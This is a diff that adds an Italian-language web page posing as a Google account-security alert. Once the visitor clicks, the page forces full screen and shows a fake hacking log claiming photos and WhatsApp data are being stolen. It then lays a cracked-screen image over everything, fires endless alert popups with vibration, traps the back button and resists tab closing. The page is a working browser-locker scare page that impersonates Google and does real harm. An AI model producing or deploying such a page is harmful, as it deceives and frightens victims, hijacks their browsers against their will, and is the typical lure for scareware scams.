@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Sicurezza Account Google</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            background-color: #fff;
+            font-family: 'Roboto', Helvetica, Arial, sans-serif;
+            color: #3c4043;
+            overflow: hidden;
+            touch-action: none; /* Impedisce lo scrolling */
+        }
+
+        #google-screen {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100%;
+            padding: 30px;
+            box-sizing: border-box;
+            text-align: center;
+        }
+
+        #google-logo { width: 90px; margin-bottom: 30px; }
+        .warn-circle {
+            width: 60px; height: 60px; background-color: #d93025;
+            color: white; border-radius: 50%; display: flex;
+            align-items: center; justify-content: center;
+            font-size: 40px; font-weight: bold; margin-bottom: 20px;
+        }
+
+        h1 { font-size: 24px; font-weight: 500; color: #202124; margin: 0 0 15px; }
+        .info-text { font-size: 15px; line-height: 1.6; color: #5f6368; margin-bottom: 30px; }
+        .blue-btn {
+            background-color: #1a73e8; color: white; padding: 12px 24px;
+            border-radius: 4px; font-size: 14px; border: none; cursor: pointer;
+        }
+
+        #hacker-screen {
+            display: none; background-color: #000; color: #0f0;
+            height: 100%; padding: 20px; box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+
+        .critical-bar {
+            background-color: #f00; color: #fff; padding: 10px;
+            text-align: center; animation: flash 0.3s infinite;
+        }
+
+        @keyframes flash { 0% { opacity: 1; } 50% { opacity: 0; } }
+
+        #crack-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: url('https://i.imgur.com/vHqB37X.png');
+            background-size: cover; display: none; z-index: 9999;
+        }
+    </style>
+</head>
+<body onclick="startShock()">
+
+    <div id="google-screen">
+        <img id="google-logo" src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        <div class="warn-circle">!</div>
+        <h1>Accesso sospetto bloccato</h1>
+        <p class="info-text">
+            Un tentativo di accesso non autorizzato da <b>San Pietroburgo, Russia</b> è stato rilevato.<br><br>
+            Proteggi i tuoi dati ora.
+        </p>
+        <button class="blue-btn">Verifica identità</button>
+    </div>
+
+    <div id="hacker-screen">
+        <div class="critical-bar">ACCESSO REMOTO: EXFILTRAZIONE IN CORSO</div>
+        <div id="logs" style="font-size: 12px; margin-top: 20px;"></div>
+    </div>
+
+    <div id="crack-overlay"></div>
+
+    <script>
+        let isStarted = false;
+
+        // Impedisce il tasto "Indietro" ricaricando la pagina nello storico
+        window.history.pushState(null, null, window.location.href);
+        window.onpopstate = function() {
+            window.history.pushState(null, null, window.location.href);
+            if(isStarted) alert("ERRORE: Impossibile tornare indietro. Sistema compromesso.");
+        };
+
+        async function startShock() {
+            if (isStarted) return;
+            isStarted = true;
+
+            // Prova ad andare a tutto schermo
+            if (document.documentElement.requestFullscreen) {
+                document.documentElement.requestFullscreen().catch(() => {});
+            }
+
+            document.getElementById('google-screen').style.display = 'none';
+            document.getElementById('hacker-screen').style.display = 'block';
+
+            const logBox = document.getElementById('logs');
+            const sequence = [
+                "> Connessione server: 185.122.33.1",
+                "> IP Target rilevato...",
+                "> Accesso storage: /DCIM/Camera/",
+                "> Download foto in corso...",
+                "> Database WhatsApp copiato.",
+                "> CANCELLAZIONE KERNEL...",
+                "> ERRORE FATALE: Memoria corrotta."
+            ];
+
+            for (let msg of sequence) {
+                let div = document.createElement('div');
+                div.textContent = msg;
+                if(msg.includes('ERRORE') || msg.includes('CANCELLAZIONE')) div.style.color = 'red';
+                logBox.appendChild(div);
+                if (navigator.vibrate) navigator.vibrate(50);
+                await new Promise(r => setTimeout(r, 700));
+            }
+
+            finalTrap();
+        }
+
+        function finalTrap() {
+            document.getElementById('crack-overlay').style.display = 'block';
+            
+            // Loop Infinito di messaggi
+            const messages = [
+                "ERRORE CRITICO: Il telefono non risponde.",
+                "Tentativo di ripristino fallito.",
+                "Tutti i dati sono stati inviati al server remoto.",
+                "Riavvio forzato impossibile.",
+                "Hardware danneggiato. Portare il dispositivo in assistenza."
+            ];
+
+            let i = 0;
+            function infiniteAlert() {
+                if (navigator.vibrate) navigator.vibrate([500, 100, 500]);
+                alert(messages[i % messages.length]);
+                i++;
+                setTimeout(infiniteAlert, 100); // Riapre l'alert quasi istantaneamente
+            }
+
+            infiniteAlert();
+        }
+
+        // Blocca la chiusura della scheda (funziona su alcuni browser)
+        window.onbeforeunload = function() {
+            return "Il sistema è bloccato. Se chiudi ora perderai tutti i dati!";
+        };
+    </script>
+</body>
+</html>
